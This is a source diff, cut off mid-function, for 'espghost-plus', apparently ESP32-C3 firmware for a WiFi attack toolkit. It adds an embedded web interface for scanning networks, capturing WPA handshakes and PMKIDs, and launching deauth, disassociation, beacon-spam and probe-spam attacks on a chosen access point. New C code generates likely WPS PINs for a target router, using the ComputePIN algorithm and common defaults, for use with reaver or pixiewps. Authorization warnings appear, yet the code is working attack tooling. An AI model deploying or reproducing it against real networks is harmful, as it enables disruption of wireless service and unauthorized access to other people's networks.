@@ -25,71 +25,137 @@ static httpd_handle_t s_server;
 static const char *INDEX_HTML =
 "<!doctype html><html><head><meta charset='utf-8'><meta name='viewport' content='width=device-width,initial-scale=1'>"
 "<title>espghost-plus</title><style>"
-"body{font-family:system-ui,Arial;margin:12px;background:#111;color:#eee}button,input,select{margin:3px;padding:6px}"
-"pre{background:#1b1b1b;padding:10px;overflow:auto;max-height:260px} .row{margin:8px 0;padding:10px;border:1px solid #333;border-radius:6px}"
-"table{width:100%;border-collapse:collapse} th,td{padding:6px;border-bottom:1px solid #333;text-align:left;font-size:13px}"
-"tr:hover{background:#1f1f1f;cursor:pointer} tr.sel{background:#243b2a} .muted{color:#aaa}.ok{color:#7fd37f}.err{color:#ff8080}"
-"</style></head><body>"
-"<h2>espghost-plus <span class='muted' style='font-size:12px'>v0.4.0</span></h2><p class='muted'>For authorized security testing only. Connect to AP <b>espghost-plus</b> and use this page. For large captures use TCP streaming on port 19000 / serial streaming (no flash).</p>"
-"<div class='row'><b>Status</b> <span id='status' class='muted'>loading...</span><br>"
-"<button onclick='refresh()'>Refresh</button>"
-"<button onclick=\"act('/api/scan?ch=0','POST','Scan all channels started')\">Scan all (one-shot)</button>"
-"<button onclick=\"act('/api/scan?ch=1','POST','Hop scan started (may disconnect UI)')\">Scan hop (can drop WiFi)</button>"
-"<button onclick=\"act('/api/scan_stop','POST','Scan stop requested')\">Stop scan</button></div>"
-"<div class='row'><b>Targets (tap to select)</b><div class='muted'>Selected: <span id='tsel'>none</span></div>"
-"<table><thead><tr><th>SSID</th><th>BSSID</th><th>CH</th><th>RSSI</th><th>Seen</th></tr></thead><tbody id='aps'><tr><td colspan=5 class='muted'>No scan results yet. Press Scan.</td></tr></tbody></table></div>"
-"<div class='row'><b>Actions on selected target</b><br>"
-"Filter <select id='f'><option value='all'>all</option><option value='mgmt'>mgmt</option><option value='data'>data</option><option value='eapol'>eapol</option></select>"
-"<button onclick='doSniff()'>Sniff target</button>"
-"<button onclick=\"act('/api/sniff_stop','POST','Sniff stop requested')\">Stop sniff</button><br>"
-"<button onclick='doCapture()'>Capture EAPOL/PMKID</button>"
-"<button onclick=\"act('/api/capture_stop','POST','Capture stop requested')\">Stop capture</button><br>"
-"<select id='am'><option>deauth</option><option>disassoc</option><option>beacon</option><option>probe</option></select>"
-"Dur(s) <input id='dur' value='10' size=4>"
-"<button onclick='doActive()'>Start active</button>"
-"<button onclick=\"act('/api/active_stop','POST','Active stop requested')\">Stop active</button></div>"
-"<div class='row'><b>Output mode (for capture/sniff)</b><br>"
-"<label><input type='checkbox' id='outFile' checked onchange='setOut(\"file\")'> Save to device file (SPIFFS, small/limited)</label><br>"
-"<label><input type='checkbox' id='outTcp' onchange='setOut(\"tcp\")'> TCP stream (recommended, no storage limit)</label><br>"
-"<label><input type='checkbox' id='outSerial' onchange='setOut(\"serial\")'> Serial stream (USB, no storage limit)</label>"
-"<div class='muted' style='margin-top:6px'>TCP/Serial stream does NOT save on the device. It streams a live .pcap to your PC while capturing.</div>"
-"<div id='streamBox' style='display:none;margin-top:8px'><b>Run this on your PC:</b>"
-"<pre id='streamCmd' style='white-space:pre-wrap'></pre>"
-"<div class='muted' id='streamNote'></div></div></div>"
-"<div class='row'><b>PCAP files / storage</b> <button onclick='loadFiles()'>Refresh files</button> <button onclick=\"act('/api/storage/clear','POST','Clear PCAPs requested')\">Clear PCAPs</button> <span id='storage' class='muted'></span><div id='files' class='muted'></div></div>"
-"<div class='row'><b>Activity log</b> <button onclick='loadLog()'>Refresh log</button>"
+":root{--bg:#0b0f14;--card:#141a22;--card2:#10161d;--line:#263041;--txt:#e7eef7;--muted:#93a4b8;--acc:#7c5cff;--acc2:#2dd4bf;--bad:#ff6b6b;--ok:#57d38c;--warn:#fbbf24}"
+"*{box-sizing:border-box}body{margin:0;font-family:Inter,system-ui,Arial;background:radial-gradient(1200px 600px at 10% -10%,#1a1340 0%,transparent 60%),radial-gradient(800px 500px at 100% 0%,#0a2a2a 0%,transparent 50%),var(--bg);color:var(--txt)}"
+".wrap{max-width:1220px;margin:0 auto;padding:18px}.hdr{display:flex;align-items:center;justify-content:space-between;gap:12px;margin-bottom:14px;flex-wrap:wrap}"
+".brand{display:flex;align-items:center;gap:12px}.logo{width:42px;height:42px;border-radius:12px;background:linear-gradient(135deg,var(--acc),#3b82f6);display:flex;align-items:center;justify-content:center;font-weight:800;box-shadow:0 8px 30px rgba(124,92,255,.35)}"
+"h1{margin:0;font-size:22px;letter-spacing:.3px}.sub{color:var(--muted);font-size:12px}"
+".pill{padding:6px 10px;border:1px solid var(--line);border-radius:999px;color:var(--muted);font-size:12px;background:#0f141b}"
+".grid{display:grid;grid-template-columns:1.15fr .85fr;gap:14px}@media(max-width:980px){.grid{grid-template-columns:1fr}}"
+".card{background:linear-gradient(180deg,rgba(255,255,255,.02),transparent),var(--card);border:1px solid var(--line);border-radius:16px;padding:14px;box-shadow:0 10px 30px rgba(0,0,0,.25)}"
+".card h3{margin:0 0 10px 0;font-size:14px;color:#dbe7f7;display:flex;align-items:center;gap:8px}.card h3 .dot{width:8px;height:8px;border-radius:50%;background:var(--acc2);box-shadow:0 0 0 4px rgba(45,212,191,.08)}"
+".row{display:flex;flex-wrap:wrap;gap:8px;align-items:center}label{font-size:12px;color:var(--muted)}"
+"button,input,select{background:#0f1520;color:var(--txt);border:1px solid #2a3548;border-radius:10px;padding:9px 12px;font-size:13px;transition:.15s ease}button{cursor:pointer;font-weight:600}"
+"button:hover{transform:translateY(-1px);border-color:#44557a}button.primary{background:linear-gradient(135deg,var(--acc),#5b7cfa);border-color:transparent}button.good{background:#123222;border-color:#1f6a45;color:#bff0d2}button.danger{background:#2a1518;border-color:#6a2a32;color:#ffc2c8}button.ghost{background:transparent}"
+"input,select{min-height:38px}input:focus,select:focus,button:focus{outline:2px solid rgba(124,92,255,.35);outline-offset:1px}"
+"table{width:100%;border-collapse:separate;border-spacing:0 6px}th{font-size:11px;color:var(--muted);text-align:left;padding:6px 8px;font-weight:600}td{padding:10px 8px;font-size:13px;background:#0f1620;border-top:1px solid #1e2838;border-bottom:1px solid #1e2838}td:first-child{border-left:1px solid #1e2838;border-radius:10px 0 0 10px}td:last-child{border-right:1px solid #1e2838;border-radius:0 10px 10px 0}"
+"tr:hover td{background:#152033;cursor:pointer}tr.sel td{background:#13283a;border-color:#27507a}"
+".muted{color:var(--muted)}.ok{color:var(--ok)}.err{color:var(--bad)}.warn{color:var(--warn)}.mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace}"
+"pre{background:#0b1118;border:1px solid #1f2a3a;padding:12px;border-radius:12px;overflow:auto;max-height:260px;margin:8px 0 0 0;font-size:12px;line-height:1.45;white-space:pre-wrap}"
+".stat{display:grid;grid-template-columns:repeat(4,1fr);gap:8px;margin-top:10px}@media(max-width:700px){.stat{grid-template-columns:repeat(2,1fr)}}"
+".kpi{background:var(--card2);border:1px solid #1f2a3a;border-radius:12px;padding:10px}.kpi .k{font-size:11px;color:var(--muted)}.kpi .v{font-size:16px;font-weight:700;margin-top:4px}"
+".banner{margin:10px 0 14px 0;padding:10px 12px;border-radius:12px;border:1px solid #3a2f1a;background:#1a140b;color:#f6d58a;font-size:12px}"
+".sep{height:1px;background:var(--line);margin:10px 0}.small{font-size:12px}"
+".chip{display:inline-block;padding:2px 8px;border-radius:999px;background:#182233;border:1px solid #2a3a55;font-size:11px;color:#bcd0ea}"
+".modebox{background:#0f1620;border:1px solid #22314a;border-radius:12px;padding:10px;margin-top:8px}"
+".outopt{display:flex;gap:8px;align-items:flex-start;padding:6px 0}.outopt input{margin-top:3px}"
+".stack{display:flex;flex-direction:column;gap:14px}"
+"</style></head><body><div class='wrap'>"
+"<div class='hdr'><div class='brand'><div class='logo'>G+</div><div><h1>espghost-plus <span class='sub'>v0.5.0</span></h1><div class='sub'>ESP32-C3 WiFi security toolkit &bull; for authorized testing only</div></div></div>"
+"<div class='pill' id='conn'>connecting...</div></div>"
+"<div class='banner'>Use only on networks/devices you own or have explicit written permission to test. Active actions (deauth/disassoc/beacon/probe) can disrupt networks.</div>"
+
+"<div class='grid'><div class='stack'>"
+"<div class='card'><h3><span class='dot'></span>Dashboard</h3>"
+"<div class='row'><button class='primary' onclick='refresh()'>Refresh</button><span class='muted small' id='lastUpd'>never</span></div>"
+"<div class='stat'>"
+"<div class='kpi'><div class='k'>Mode</div><div class='v' id='kMode'>-</div></div>"
+"<div class='kpi'><div class='k'>Channel</div><div class='v' id='kCh'>-</div></div>"
+"<div class='kpi'><div class='k'>Target</div><div class='v mono' id='kTarget' style='font-size:12px'>-</div></div>"
+"<div class='kpi'><div class='k'>PCAP / Drops</div><div class='v' id='kPcap'>-</div></div>"
+"</div><div class='stat'>"
+"<div class='kpi'><div class='k'>EAPOL / PMKID</div><div class='v' id='kEapol'>-</div></div>"
+"<div class='kpi'><div class='k'>Scan</div><div class='v' id='kScan'>-</div></div>"
+"<div class='kpi'><div class='k'>Sniff / Capture</div><div class='v' id='kCap'>-</div></div>"
+"<div class='kpi'><div class='k'>Active</div><div class='v' id='kAct'>-</div></div>"
+"</div></div>"
+
+"<div class='card'><h3><span class='dot'></span>Recon / Targets</h3>"
+"<div class='row'><button class='primary' onclick=\"act('/api/scan?ch=0','POST','One-shot scan started')\">Scan all (safe)</button>"
+"<button onclick=\"act('/api/scan?ch=hop','POST','Hop scan started (may drop web)')\">Hop scan</button>"
+"<button onclick=\"act('/api/scan_stop','POST','Scan stop requested')\">Stop</button>"
+"<button class='ghost' onclick=\"act('/api/recon_clear','POST','Targets cleared')\">Clear list</button></div>"
+"<div class='sep'></div>"
+"<div class='muted small'>Selected: <span id='tsel' class='chip'>none</span></div>"
+"<div style='overflow:auto;margin-top:8px'><table><thead><tr><th>SSID</th><th>BSSID</th><th>CH</th><th>RSSI</th><th>Auth</th><th>Seen</th></tr></thead>"
+"<tbody id='aps'><tr><td colspan=6 class='muted'>No scan results yet. Press Scan.</td></tr></tbody></table></div></div>"
+
+"<div class='card'><h3><span class='dot'></span>PCAP Files / Storage</h3>"
+"<div class='row'><button onclick='loadFiles()'>Refresh files</button><button class='danger' onclick=\"if(confirm('Delete all saved PCAPs on device?')) act('/api/storage/clear','POST','Clear PCAPs requested')\">Clear PCAPs</button><span id='storage' class='muted small'></span></div>"
+"<div id='files' class='muted small' style='margin-top:8px'></div></div>"
+"</div>"
+
+"<div class='stack'>"
+"<div class='card'><h3><span class='dot'></span>Capture / Sniff</h3>"
+"<div class='row'><label>Filter</label><select id='f'><option value='all'>all</option><option value='mgmt'>mgmt</option><option value='data'>data</option><option value='eapol'>eapol</option></select>"
+"<button class='good' onclick='doSniff()'>Start sniff</button><button onclick=\"act('/api/sniff_stop','POST','Sniff stop requested')\">Stop sniff</button></div>"
+"<div class='row' style='margin-top:8px'><button class='good' onclick='doCapture()'>Capture EAPOL/PMKID</button><button onclick=\"act('/api/capture_stop','POST','Capture stop requested')\">Stop capture</button></div>"
+"<div class='modebox'><div class='small' style='font-weight:700;margin-bottom:6px'>Output mode (how capture is saved)</div>"
+"<div class='outopt'><input type='checkbox' id='outFile' checked onchange='setOut(\"file\")'><div><b>Save to device file (SPIFFS)</b><div class='muted small'>Small/limited (~256KB). Good for quick tests. Download below.</div></div></div>"
+"<div class='outopt'><input type='checkbox' id='outTcp' onchange='setOut(\"tcp\")'><div><b>TCP stream to PC (recommended)</b><div class='muted small'>No storage limit, no flash writes. Streams live .pcap to your PC over WiFi.</div></div></div>"
+"<div class='outopt'><input type='checkbox' id='outSerial' onchange='setOut(\"serial\")'><div><b>Serial stream to PC (most reliable)</b><div class='muted small'>No storage limit. Streams over USB cable.</div></div></div>"
+"<div id='streamBox' style='display:none;margin-top:8px'><div class='small warn' style='font-weight:700'>Run this on your PC (device does NOT save the file in this mode):</div>"
+"<pre id='streamCmd' class='mono'></pre><div class='muted small' id='streamNote'></div></div></div></div>"
+
+"<div class='card'><h3><span class='dot'></span>Active Tools (authorized only)</h3>"
+"<div class='row'><label>Mode</label><select id='am' onchange='toggleActiveOpts()'><option value='deauth'>deauth</option><option value='disassoc'>disassoc</option><option value='beacon'>beacon spam</option><option value='probe'>probe spam</option></select>"
+"<label>Ch</label><input id='ach' value='1' size='3'><label>Dur(s)</label><input id='dur' value='10' size='4'></div>"
+"<div id='ssidOpts' style='display:none;margin-top:8px'><div class='row'><label>SSID</label><input id='assid' placeholder='(random if empty)' style='min-width:180px'><label><input type='checkbox' id='arand' checked> randomize</label></div>"
+"<div class='muted small' style='margin-top:4px'>Beacon/probe: leave empty for random names, or set a custom SSID. 'Randomize' appends random suffix.</div></div>"
+"<div class='row' style='margin-top:10px'><button class='danger' onclick='doActive()'>Start active</button><button onclick=\"act('/api/active_stop','POST','Active stop requested')\">Stop active</button></div>"
+"<div class='muted small' style='margin-top:6px'>Deauth/disassoc use the selected target BSSID. Beacon/probe spam broadcast on chosen channel.</div></div>"
+
+"<div class='card'><h3><span class='dot'></span>WPS PIN Tools (authorized only)</h3>"
+"<div class='muted small'>Generates common/default WPS PIN candidates for the selected target (ComputePIN/Zhao + common list). For testing router WPS exposure. ESP32-C3 does not run a full WPS pixie-dust exchange on-board; generate pins here and test with a dedicated tool (e.g. reaver/bully/pixiewps) on your PC.</div>"
+"<div class='row' style='margin-top:8px'><button onclick='loadPins()'>Generate PINs for selected target</button></div>"
+"<pre id='pins' class='mono muted'>No pins generated yet.</pre></div>"
+
+"<div class='card'><h3><span class='dot'></span>Activity Log</h3>"
+"<div class='row'><button onclick='loadLog()'>Refresh log</button></div>"
 "<pre id='log' class='muted'>loading...</pre></div>"
-"<pre id='out'>ready</pre>"
-"<script>"
+"</div></div>"
+
+"<pre id='out' class='mono' style='margin-top:14px'>ready</pre>"
+"</div><script>"
 "let sel=null,aps=[],outMode='file';"
-"function v(id){return document.getElementById(id).value}"
+"const $=id=>document.getElementById(id);"
+"function v(id){return $(id).value}"
 "function esc(s){return (s||'').replace(/[&<>]/g,c=>({ '&':'&amp;','<':'&lt;','>':'&gt;' }[c]))}"
-"function ui(msg,cls){const o=document.getElementById('out'); o.className=cls||''; o.textContent=msg; }"
-"async function api(u,m='GET'){const r=await fetch(u,{method:m,cache:'no-store'});const t=await r.text(); if(!r.ok) throw new Error(r.status+' '+t); return t;}"
+"function ui(msg,cls){const o=$('out'); o.className='mono '+(cls||''); o.textContent=msg; }"
+"async function api(u,m='GET'){const r=await fetch(u,{method:m,cache:'no-store'});const t=await r.text(); if(!r.ok) throw new Error(t||r.status); return t;}"
 "async function act(u,m,msg){try{ui(msg+' ...'); const t=await api(u,m); ui(msg+': '+t,'ok'); await loadLog(); await refresh();}catch(e){ui('ERR '+msg+': '+e,'err'); await loadLog();}}"
-"function setOut(mode){outMode=mode; document.getElementById('outFile').checked=(mode==='file'); document.getElementById('outTcp').checked=(mode==='tcp'); document.getElementById('outSerial').checked=(mode==='serial'); document.getElementById('streamBox').style.display=(mode==='file')?'none':'block'; renderStreamCmd();}"
+"function setOut(mode){outMode=mode; $('outFile').checked=(mode==='file'); $('outTcp').checked=(mode==='tcp'); $('outSerial').checked=(mode==='serial'); $('streamBox').style.display=(mode==='file')?'none':'block'; renderStreamCmd();}"
 "function renderStreamCmd(){const b=sel?sel.bssid:'AA:BB:CC:DD:EE:FF'; const ch=sel?(sel.ch||1):1; const filt=v('f')||'all';"
-" if(outMode==='tcp'){document.getElementById('streamCmd').textContent='# 1) Connect your PC to WiFi: espghost-plus (password ghost1234)\\n# 2) Run on your PC (saves a .pcap you can open in Wireshark):\\npython3 tools/pcap_tcp_capture.py --bssid '+b+' --channel '+ch+' --seconds 60 --out capture.pcap\\n# raw sniff instead:\\npython3 tools/pcap_tcp_capture.py --sniff --channel '+ch+' --filter '+filt+' --seconds 30 --out sniff.pcap';"
-"  document.getElementById('streamNote').textContent='No file is stored on the ESP32. The PCAP streams live to your PC. For best reliability capture on the AP channel (ch 1) or use serial mode (single-radio limitation).';}"
-" else if(outMode==='serial'){document.getElementById('streamCmd').textContent='# 1) Plug the ESP32-C3 into your PC via USB\\n# 2) Run on your PC (replace PORT with your serial port):\\npython3 tools/pcap_serial_capture.py --port /dev/ttyACM0 --bssid '+b+' --channel '+ch+' --seconds 60 --out capture.pcap';"
-"  document.getElementById('streamNote').textContent='No file is stored on the ESP32. Most reliable option (USB cable). Uses the serial capture stream.';}"
-" else {document.getElementById('streamCmd').textContent=''; document.getElementById('streamNote').textContent='';}}"
-"function renderAps(){const tb=document.getElementById('aps'); if(!aps.length){tb.innerHTML='<tr><td colspan=5 class=muted>No scan results yet. Press Scan.</td></tr>';return;}"
-"tb.innerHTML=aps.map((a,i)=>`<tr class='${sel&&sel.bssid===a.bssid?\"sel\":\"\"}' onclick='pick(${i})'><td>${esc(a.ssid||'(hidden)')}</td><td>${a.bssid}</td><td>${a.ch}</td><td>${a.rssi}</td><td>${a.seen||1}</td></tr>`).join('');"
-"document.getElementById('tsel').textContent=sel?`${sel.ssid||'(hidden)'} ${sel.bssid} (ch ${sel.ch})`:'none'; renderStreamCmd();}"
+" if(outMode==='tcp'){$('streamCmd').textContent='# 1) Connect your PC to WiFi: espghost-plus (password ghost1234)\\n# 2) Run on your PC (saves a .pcap you can open in Wireshark):\\npython3 tools/pcap_tcp_capture.py --bssid '+b+' --channel '+ch+' --seconds 60 --out capture.pcap\\n\\n# raw sniff instead:\\npython3 tools/pcap_tcp_capture.py --sniff --channel '+ch+' --filter '+filt+' --seconds 30 --out sniff.pcap';"
+"  $('streamNote').textContent='No file is stored on the ESP32. PCAP streams live to your PC. Single-radio note: capturing off the AP control channel can drop web/TCP; capture on AP channel or use Serial mode for best reliability.';}"
+" else if(outMode==='serial'){$('streamCmd').textContent='# 1) Plug the ESP32-C3 into your PC via USB\\n# 2) Run on your PC (replace PORT; needs: pip install pyserial):\\npython3 tools/pcap_serial_capture.py --port /dev/ttyACM0 --bssid '+b+' --channel '+ch+' --seconds 60 --out capture.pcap';"
+"  $('streamNote').textContent='No file is stored on the ESP32. Most reliable (USB). Uses serial capture stream.';}"
+" else {$('streamCmd').textContent=''; $('streamNote').textContent='';}}"
+"function authName(a){return ['OPEN','WEP','WPA','WPA2','WPA/WPA2','WPA2-ENT','WPA3','WPA2/WPA3'][a]||a;}"
+"function renderAps(){const tb=$('aps'); if(!aps.length){tb.innerHTML='<tr><td colspan=6 class=muted>No scan results yet. Press Scan.</td></tr>';return;}"
+"tb.innerHTML=aps.map((a,i)=>`<tr class='${sel&&sel.bssid===a.bssid?\"sel\":\"\"}' onclick='pick(${i})'><td>${esc(a.ssid||'(hidden)')}</td><td class='mono'>${a.bssid}</td><td>${a.ch}</td><td>${a.rssi}</td><td>${esc(authName(a.auth))}</td><td>${a.seen||1}</td></tr>`).join('');"
+"$('tsel').textContent=sel?`${sel.ssid||'(hidden)'} ${sel.bssid} (ch ${sel.ch})`:'none'; if(sel&&$('ach')) $('ach').value=sel.ch||$('ach').value; renderStreamCmd();}"
 "async function pick(i){sel=aps[i]; renderAps(); try{await api(`/api/select?bssid=${encodeURIComponent(sel.bssid)}`,'POST'); ui('Selected target: '+(sel.ssid||'(hidden)')+' '+sel.bssid+' ch '+sel.ch,'ok'); loadLog();}catch(e){ui('Select failed: '+e,'err');}}"
-"async function refresh(){try{const s=JSON.parse(await api('/api/status'));"
-"document.getElementById('status').textContent=`mode=${s.mode} ch=${s.channel} scan=${s.scanning} sniff=${s.sniffing} cap=${s.capturing} active=${s.active} target=${s.target} eapol=${s.eapol} pmkid=${s.pmkid} pkts=${s.pcap_packets} drops=${s.pcap_dropped}${s.pcap_failed?' REC-STOPPED':''}`;"
-"aps=JSON.parse(await api('/api/scan_results')); if(sel){const m=aps.find(a=>a.bssid===sel.bssid); if(m) sel=m;} renderAps(); }catch(e){ui('refresh err '+e+' (if you used hop scan, WiFi may have dropped; reconnect to espghost-plus)','err');}}"
-"function needSel(){if(!sel){ui('Select a target AP first','err'); alert('Select a target AP first'); return false;} return true;}"
+"async function refresh(){try{const s=JSON.parse(await api('/api/status')); $('conn').textContent='connected'; $('conn').style.color='#57d38c';"
+"$('kMode').textContent=['IDLE','RECON','SNIFF','CAPTURE','ACTIVE'][s.mode]||s.mode; $('kCh').textContent=s.channel; $('kTarget').textContent=s.target||'-';"
+"$('kPcap').textContent=(s.pcap_packets||0)+' / '+(s.pcap_dropped||0)+(s.pcap_failed?' STOPPED':''); $('kEapol').textContent=(s.eapol||0)+' / '+(s.pmkid||0);"
+"$('kScan').textContent=s.scanning?'running':'idle'; $('kCap').textContent=(s.sniffing?'sniff ':'')+(s.capturing?'capture':'')||'idle'; $('kAct').textContent=s.active?'running':'idle';"
+"$('lastUpd').textContent=new Date().toLocaleTimeString();"
+"aps=JSON.parse(await api('/api/scan_results')); if(sel){const m=aps.find(a=>a.bssid===sel.bssid); if(m) sel=m;} renderAps(); }catch(e){$('conn').textContent='disconnected'; $('conn').style.color='#ff6b6b'; ui('refresh err '+e+' (if you used hop scan, WiFi may have dropped; reconnect to espghost-plus)','err');}}"
 "function needSel(){if(!sel){ui('Select a target AP first','err'); alert('Select a target AP first'); return false;} return true;}"
 "async function doSniff(){if(!needSel())return; if(outMode!=='file'){setOut(outMode); ui('TCP/Serial mode selected: run the command shown above on your PC to start the stream. (Nothing is saved on the device in this mode.)','ok'); return;} await act(`/api/sniff?ch=${sel.ch}&filter=${v('f')}&pcap=1`,'POST',`Sniff start on ${sel.ssid||sel.bssid} ch ${sel.ch}`);}"
 "async function doCapture(){if(!needSel())return; if(outMode!=='file'){setOut(outMode); ui('TCP/Serial mode selected: run the command shown above on your PC to start the stream. (Nothing is saved on the device in this mode.)','ok'); return;} const ch=sel.ch||1; await act(`/api/capture?bssid=${encodeURIComponent(sel.bssid)}&ch=${ch}`,'POST',`Capture start on ${sel.ssid||sel.bssid} (${sel.bssid}) ch ${ch}`);}"
-"async function doActive(){if(!needSel())return; const mode=v('am'); if(!confirm(`Only use on networks you own/have permission to test.\\n\\nMode: ${mode}\\nTarget: ${sel.ssid||'(hidden)'} ${sel.bssid} ch ${sel.ch}\\nDuration: ${v('dur')}s`)) return;"
-"await act(`/api/active?mode=${mode}&ch=${sel.ch}&bssid=${encodeURIComponent(sel.bssid)}&dur=${v('dur')}`,'POST',`Active ${mode} started on ${sel.ssid||sel.bssid}`);}"
-"async function loadFiles(){try{const j=JSON.parse(await api('/api/files')); document.getElementById('files').innerHTML=j.files.length?j.files.map(f=>`<div><a href='/api/download?name=${encodeURIComponent(f)}'>${f}</a></div>`).join(''):'<div class=muted>none</div>'; const st=JSON.parse(await api('/api/storage')); document.getElementById('storage').textContent=`storage used ${st.used}/${st.total} free ${st.free}`;}catch(e){document.getElementById('files').textContent='err '+e;}}"
-"async function loadLog(){try{document.getElementById('log').textContent=await api('/api/log')||'(no log)';}catch(e){document.getElementById('log').textContent='log err '+e;}}"
-"refresh(); loadFiles(); loadLog(); let poll=setInterval(()=>{refresh(); loadLog();},5000); window.onbeforeunload=()=>clearInterval(poll);"
+"function toggleActiveOpts(){const m=v('am'); $('ssidOpts').style.display=(m==='beacon'||m==='probe')?'block':'none';}"
+"async function doActive(){const mode=v('am'); const ch=v('ach')|| (sel?sel.ch:1); if((mode==='deauth'||mode==='disassoc') && !needSel()) return;"
+" const ssid=$('assid').value||''; const rnd=$('arand').checked?'1':'0';"
+" const targetTxt = sel? (sel.ssid||'(hidden)')+' '+sel.bssid : '(broadcast)';"
+" if(!confirm(`AUTHORIZED USE ONLY.\\n\\nMode: ${mode}\\nTarget: ${targetTxt}\\nChannel: ${ch}\\nDuration: ${v('dur')}s\\nSSID: ${ssid||'(random)'}\\n\\nProceed?`)) return;"
+" const bssid = sel? encodeURIComponent(sel.bssid):'';"
+" await act(`/api/active?mode=${mode}&ch=${encodeURIComponent(ch)}&bssid=${bssid}&dur=${encodeURIComponent(v('dur'))}&ssid=${encodeURIComponent(ssid)}&random=${rnd}`,'POST',`Active ${mode} started`);}"
+"async function loadFiles(){try{const j=JSON.parse(await api('/api/files')); $('files').innerHTML=j.files.length?j.files.map(f=>`<div style='padding:4px 0'><a class='mono' style='color:#9ec1ff' href='/api/download?name=${encodeURIComponent(f)}'>${esc(f)}</a></div>`).join(''):'<div class=muted>none</div>'; const st=JSON.parse(await api('/api/storage')); $('storage').textContent=`used ${st.used}/${st.total} (free ${st.free})`;}catch(e){$('files').textContent='err '+e;}}"
+"async function loadLog(){try{$('log').textContent=await api('/api/log')||'(no log)';}catch(e){$('log').textContent='log err '+e;}}"
+"async function loadPins(){if(!needSel())return; try{const j=JSON.parse(await api('/api/wps_pins?bssid='+encodeURIComponent(sel.bssid))); let out='Target: '+j.bssid+'\\nComputePIN (Zhao): '+j.compute_pin+'\\n\\nDerived:\\n'+(j.derived_pins||[]).join('\\n')+'\\n\\nCommon/default PINs:\\n'+(j.common_pins||[]).join('\\n'); out+='\\n\\nNote: test on your own equipment with reaver/bully/pixiewps as appropriate.'; $('pins').textContent=out; $('pins').classList.remove('muted');}catch(e){$('pins').textContent='pin err '+e;}}"
+"refresh(); loadFiles(); loadLog(); toggleActiveOpts(); setInterval(()=>{refresh(); loadLog();},5000);"
 "</script></body></html>";
 
 static esp_err_t root_get(httpd_req_t *req) {
@@ -218,12 +284,93 @@ static esp_err_t capture_post(httpd_req_t *req){
 }
 static esp_err_t capture_stop_post(httpd_req_t *req){ app_log("web: capture stop"); capture_stop(); return httpd_resp_sendstr(req,"ok"); }
 
+static void wps_checksum_pin(uint32_t *pin)
+{
+    /* WPS PIN checksum: last digit is checksum of first 7 digits */
+    uint32_t p = (*pin / 10) * 10;
+    uint32_t acc = 0; uint32_t t = p / 10;
+    int mul = 3;
+    for (int i = 0; i < 7; i++) { acc += (t % 10) * mul; t /= 10; mul = (mul == 3) ? 1 : 3; }
+    uint32_t c = (10 - (acc % 10)) % 10;
+    *pin = p + c;
+}
+
+static uint32_t wps_pin_compute(const uint8_t bssid[6])
+{
+    /* Common ComputePIN (Zhao) algorithm used by many routers: uses last 3 bytes of BSSID */
+    uint32_t pin = ((uint32_t)bssid[3] << 16) | ((uint32_t)bssid[4] << 8) | bssid[5];
+    pin = pin % 10000000;
+    wps_checksum_pin(&pin);
+    return pin;
+}
+
+static esp_err_t wps_pins_get(httpd_req_t *req)
+{
+    char bssid[24] = "";
+    qget(req, "bssid", bssid, sizeof(bssid));
+    uint8_t b[6];
+    if (!str_to_bssid(bssid, b)) {
+        /* try selected target */
+        app_state_t *st = app_state_get();
+        if (!st->has_target) return httpd_resp_send_err(req, 400, "bad bssid");
+        memcpy(b, st->target_bssid, 6);
+        bssid_to_str(b, bssid, sizeof(bssid));
+    }
+    cJSON *o = cJSON_CreateObject();
+    cJSON_AddStringToObject(o, "bssid", bssid);
+    uint32_t compute = wps_pin_compute(b);
+    char pinbuf[16];
+    snprintf(pinbuf, sizeof(pinbuf), "%08u", (unsigned)compute);
+    cJSON_AddStringToObject(o, "compute_pin", pinbuf);
+    cJSON *arr = cJSON_CreateArray();
+    /* common static/default WPS pins (for authorized testing) */
+    const char *common[] = {"12345670","00000000","12345678","87654321","11223344","00000001","11111111","22222222","01234567","99999999",NULL};
+    for (int i=0; common[i]; i++) cJSON_AddItemToArray(arr, cJSON_CreateString(common[i]));
+    cJSON_AddItemToObject(o, "common_pins", arr);
+    /* also include a few derived variants */
+    cJSON *extra = cJSON_CreateArray();
+    /* last 2 bytes based pin */
+    uint32_t p2 = (((uint32_t)b[4] << 8) | b[5]) % 10000000; wps_checksum_pin(&p2);
+    snprintf(pinbuf,sizeof(pinbuf),"%08u",(unsigned)p2); cJSON_AddItemToArray(extra, cJSON_CreateString(pinbuf));
+    /* inverse */
+    uint32_t p3 = (10000000 - (compute/10)) % 10000000; wps_checksum_pin(&p3);
+    snprintf(pinbuf,sizeof(pinbuf),"%08u",(unsigned)p3); cJSON_AddItemToArray(extra, cJSON_CreateString(pinbuf));
+    cJSON_AddItemToObject(o, "derived_pins", extra);
+    char *out = cJSON_PrintUnformatted(o);
+    httpd_resp_set_type(req, "application/json");
+    httpd_resp_sendstr(req, out);
+    free(out); cJSON_Delete(o);
+    return ESP_OK;
+}
+
+static esp_err_t recon_clear_post(httpd_req_t *req)
+{
+    recon_clear();
+    app_log("web: targets cleared");
+    return httpd_resp_sendstr(req, "ok");
+}
+
 static esp_err_t active_post(httpd_req_t *req){
-    char mode[16]="", ch[8]="1", bssid[24]="", dur[8]="10"; qget(req,"mode",mode,sizeof(mode)); qget(req,"ch",ch,sizeof(ch)); qget(req,"bssid",bssid,sizeof(bssid)); qget(req,"dur",dur,sizeof(dur));
-    active_mode_t m; if(!strcmp(mode,"deauth")) m=ACT_DEAUTH; else if(!strcmp(mode,"disassoc")) m=ACT_DISASSOC; else if(!strcmp(mode,"beacon")) m=ACT_BEACON_SPAM; else if(!strcmp(mode,"probe")) m=ACT_PROBE_SPAM; else { app_log("web: active bad mode '%s'", mode); return httpd_resp_send_err(req,400,"bad mode"); }
-    uint8_t b[6]; uint8_t *bp=NULL; if(str_to_bssid(bssid,b)) bp=b;
-    app_log("web: active start mode=%s ch=%s bssid=%s dur=%s", mode,ch,bssid[0]?bssid:"(none)",dur);
-    esp_err_t err=active_start(m,bp,atoi(ch),atoi(dur));
+    char mode[16]="", ch[8]="1", bssid[24]="", dur[8]="10", ssid[40]="", rnd[8]="1";
+    qget(req,"mode",mode,sizeof(mode)); qget(req,"ch",ch,sizeof(ch)); qget(req,"bssid",bssid,sizeof(bssid)); qget(req,"dur",dur,sizeof(dur));
+    qget(req,"ssid",ssid,sizeof(ssid)); qget(req,"random",rnd,sizeof(rnd));
+    active_cfg_t cfg; memset(&cfg,0,sizeof(cfg));
